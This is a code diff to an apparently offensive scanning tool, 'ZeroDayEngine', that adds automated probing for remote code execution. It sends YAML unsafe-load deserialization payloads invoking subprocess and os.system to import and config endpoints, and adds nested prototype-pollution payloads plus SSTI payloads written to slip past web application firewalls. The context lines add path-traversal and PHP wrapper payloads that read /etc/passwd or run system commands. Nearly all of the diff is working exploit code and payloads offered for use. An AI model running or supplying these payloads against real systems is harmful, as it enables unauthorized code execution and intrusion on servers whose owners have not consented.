@@ -560,6 +560,68 @@ class ZeroDayEngine:
                     except:
                         pass
 
+            # YAML/DESERIALIZATION PROBING: Test import/config/data endpoints
+            if any(kw in ep_path.lower() for kw in ['import', 'yaml', 'config', 'data', 'load', 'parse']):
+                yaml_payloads = [
+                    ('!!python/object/apply:subprocess.check_output [["id"]]', 'yaml_rce'),
+                    ('!!python/object/apply:os.system ["id"]', 'yaml_system'),
+                    ('!!python/object/new:subprocess.check_output\nargs: [["id"]]', 'yaml_new'),
+                ]
+                for yaml_payload, yprobe_type in yaml_payloads:
+                    # Try as GET param
+                    for param_name in ['data', 'config', 'payload', 'input', 'yaml']:
+                        yenc = urllib.parse.quote(yaml_payload)
+                        ysep = '&' if '?' in ep_path else '?'
+                        yurl = f'{ep_path}{ysep}{param_name}={yenc}'
+                        try:
+                            yst, ybody, ytm = await self._fetch(yurl)
+                            if 'uid=' in ybody and 'gid=' in ybody:
+                                self._log(f'  🔥 YAML RCE! {yprobe_type} on {ep_path}&{param_name}=', '91')
+                                probe = Probe(payload=f'YAML:{yaml_payload[:60]}', param=param_name,
+                                              endpoint=ep_path, status=yst, body=ybody[:500],
+                                              time_ms=ytm, rce=True, reflected=True)
+                                probes.append(probe)
+                                self.discoveries.append(ZeroDayResult(
+                                    payload=yaml_payload, endpoint=ep_path, param=param_name,
+                                    vuln_type='deser', rce=True, fitness=1.0,
+                                    mutations_from_parent=['yaml_deserialization'],
+                                    parent_payload=yaml_payload, generation=0,
+                                    discovery_time=time.time()))
+                                self.db.record_discovery(
+                                    target=self.target, port=self.port,
+                                    endpoint=ep_path, param=param_name,
+                                    payload=yaml_payload, vuln_type='deser',
+                                    rce=True, fitness=1.0,
+                                    notes=f'YAML unsafe_load RCE via {param_name} param')
+                                break
+                        except:
+                            pass
+                    # Try as POST body
+                    try:
+                        yst, ybody, ytm = await self._fetch(
+                            ep_path, method='POST', body=yaml_payload,
+                            headers={'Content-Type': 'text/yaml'})
+                        if 'uid=' in ybody and 'gid=' in ybody:
+                            self._log(f'  🔥 YAML RCE (POST)! {yprobe_type} on {ep_path}', '91')
+                            probe = Probe(payload=f'YAML-POST:{yaml_payload[:60]}', param='body',
+                                          endpoint=ep_path, status=yst, body=ybody[:500],
+                                          time_ms=ytm, rce=True, reflected=True)
+                            probes.append(probe)
+                            self.discoveries.append(ZeroDayResult(
+                                payload=f'POST:{yaml_payload}', endpoint=ep_path, param='body',
+                                vuln_type='deser', rce=True, fitness=1.0,
+                                mutations_from_parent=['yaml_post_deserialization'],
+                                parent_payload=yaml_payload, generation=0,
+                                discovery_time=time.time()))
+                            self.db.record_discovery(
+                                target=self.target, port=self.port,
+                                endpoint=ep_path, param='POST:body',
+                                payload=yaml_payload, vuln_type='deser',
+                                rce=True, fitness=1.0,
+                                notes='YAML unsafe_load RCE via POST body')
+                    except:
+                        pass
+
             for param in params[:12]:  # GET params
                 for payload, probe_type in diagnostics:
                     enc = urllib.parse.quote(payload)
@@ -769,7 +831,14 @@ class ZeroDayEngine:
                                '{"__proto__":{"rce":true}}',
                                '{"__proto__":{"polluted":true}}',
                                '{"__proto__":{"isAdmin":true,"role":"admin"}}',
-                               '{"constructor":{"prototype":{"admin":true}}}']:
+                               '{"constructor":{"prototype":{"admin":true}}}',
+                               # Nested bypasses (evade top-level __proto__ strip)
+                               '{"a":{"__proto__":{"admin":true}}}',
+                               '{"a":{"__proto__":{"rce":true}}}',
+                               '{"x":{"constructor":{"prototype":{"admin":true}}}}',
+                               '{"a":{"b":{"__proto__":{"admin":true}}}}',
+                               '{"admin":true,"__proto__":null,"a":{"__proto__":{"rce":true}}}',
+                               ]:
                         try:
                             cmd_url = api_path + ('&cmd=id' if '?' in api_path else '?cmd=id')
                             jst, jbody, jtm = await self._fetch(
@@ -1310,7 +1379,15 @@ class ZeroDayEngine:
                      "${T(java.lang.Runtime).getRuntime().exec('id')}",
                      "{{request.application.__globals__.__builtins__.__import__('os').popen('id').read()}}",
                      "<#assign ex='freemarker.template.utility.Execute'?new()>${ex('id')}",
-                     "{{_self.env.registerUndefinedFilterCallback('system')}}{{_self.env.getFilter('id')}}"],
+                     "{{_self.env.registerUndefinedFilterCallback('system')}}{{_self.env.getFilter('id')}}",
+                     # WAF bypass SSTI — avoid {{, }}, __class__, __mro__, __subclasses__, config., request.
+                     "{%set x=lipsum|attr('\\x5f\\x5fglobals\\x5f\\x5f')%}{%set o=x['os']%}{{o.popen('id').read()}}",
+                     "{{lipsum|attr('\\x5f\\x5fglobals\\x5f\\x5f')|attr('\\x5f\\x5fgetitem\\x5f\\x5f')('os')|attr('popen')('id')|attr('read')()}}",
+                     "{{cycler|attr('\\x5f\\x5finit\\x5f\\x5f')|attr('\\x5f\\x5fglobals\\x5f\\x5f')|attr('\\x5f\\x5fgetitem\\x5f\\x5f')('os')|attr('popen')('id')|attr('read')()}}",
+                     "{{joiner|attr('\\x5f\\x5finit\\x5f\\x5f')|attr('\\x5f\\x5fglobals\\x5f\\x5f')|attr('\\x5f\\x5fgetitem\\x5f\\x5f')('os')|attr('popen')('id')|attr('read')()}}",
+                     "{{namespace|attr('\\x5f\\x5finit\\x5f\\x5f')|attr('\\x5f\\x5fglobals\\x5f\\x5f')|attr('\\x5f\\x5fgetitem\\x5f\\x5f')('os')|attr('popen')('id')|attr('read')()}}",
+                     "{%print(lipsum|attr('\\x5f\\x5fglobals\\x5f\\x5f'))|attr('\\x5f\\x5fgetitem\\x5f\\x5f')('os')|attr('popen')('id')|attr('read')()%}",
+                     ],
             'path': ['../../../etc/passwd', 'php://input',
                      'data://text/plain;base64,PD9waHAgc3lzdGVtKCdpZCcpOyA/Pg==',
                      'php://filter/convert.base64-encode/resource=/etc/passwd',
